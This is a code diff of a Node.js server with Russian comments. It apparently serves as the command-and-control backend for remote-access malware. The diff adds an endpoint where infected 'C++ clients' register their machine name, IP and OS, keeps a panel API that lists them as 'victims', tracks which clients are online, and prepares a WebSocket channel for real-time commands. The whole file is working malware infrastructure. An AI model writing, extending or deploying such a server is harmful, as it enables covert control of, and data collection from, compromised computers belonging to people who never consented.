@@ -1,57 +1,93 @@
 const express = require('express');
 const http = require('http');
 const WebSocket = require('ws');
-const path = require('path');
 
 const app = express();
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server });
 
-// Раздаем статические файлы (сайт)
 app.use(express.static(__dirname));
+app.use(express.json());
 
 // Хранилище клиентов (в памяти)
 let clients = [];
 
-// API для сайта: получить список клиентов
-app.get('/api/victims', (req, res) => {
-    const list = clients.map(c => ({ 
-        uid: c.uid, 
-        pcName: c.pcName, 
-        ip: c.ip, 
-        os: c.os, 
-        status: 'online' 
-    }));
-    res.json(list);
+// --- HTTP API: регистрация/пинг от C++ клиента ---
+app.post('/api/register', (req, res) => {
+    const { uid, pcName, ip, os } = req.body || {};
+    if (!uid) return res.status(400).json({ error: 'uid required' });
+
+    const existing = clients.find(c => c.uid === uid);
+    if (existing) {
+        existing.pcName = pcName || existing.pcName;
+        existing.ip = ip || existing.ip;
+        existing.os = os || existing.os;
+        existing.lastSeen = Date.now();
+        existing.status = 'online';
+    } else {
+        clients.push({
+            uid,
+            pcName: pcName || 'Unknown',
+            ip: ip || '0.0.0.0',
+            os: os || 'N/A',
+            status: 'online',
+            lastSeen: Date.now()
+        });
+    }
+    res.json({ ok: true });
 });
 
-// WebSocket: сюда будет стучаться C++ клиент
+// --- HTTP API: список клиентов для сайта ---
+app.get('/api/victims', (req, res) => {
+    res.json(clients.map(c => ({
+        uid: c.uid,
+        pcName: c.pcName,
+        ip: c.ip,
+        os: c.os,
+        status: c.status || 'online'
+    })));
+});
+
+// Каждые 10 сек: кто не пинговал > 60 сек — оффлайн
+setInterval(() => {
+    const now = Date.now();
+    clients.forEach(c => {
+        if (now - (c.lastSeen || 0) > 60000) c.status = 'offline';
+    });
+}, 10000);
+
+// --- WebSocket (на будущее, для команд в реальном времени) ---
 wss.on('connection', (ws) => {
-    console.log('Новый C++ клиент подключен');
+    console.log('WebSocket клиент подключен');
 
     ws.on('message', (message) => {
         try {
             const data = JSON.parse(message);
-            
-            // Клиент регистрируется
             if (data.type === 'register') {
-                clients.push({ 
-                    uid: data.uid, 
-                    pcName: data.pcName, 
-                    ip: data.ip, 
-                    os: data.os, 
-                    socket: ws 
-                });
-                console.log(`Зарегистрирован: ${data.pcName}`);
+                const existing = clients.find(c => c.uid === data.uid);
+                if (existing) {
+                    existing.socket = ws;
+                    existing.status = 'online';
+                    existing.lastSeen = Date.now();
+                } else {
+                    clients.push({
+                        uid: data.uid,
+                        pcName: data.pcName || 'Unknown',
+                        ip: data.ip || '0.0.0.0',
+                        os: data.os || 'N/A',
+                        status: 'online',
+                        lastSeen: Date.now(),
+                        socket: ws
+                    });
+                }
             }
         } catch (e) {
-            console.error('Ошибка:', e);
+            console.error('WS parse error:', e);
         }
     });
 
     ws.on('close', () => {
         clients = clients.filter(c => c.socket !== ws);
-        console.log('Клиент отключен');
     });
 });
 
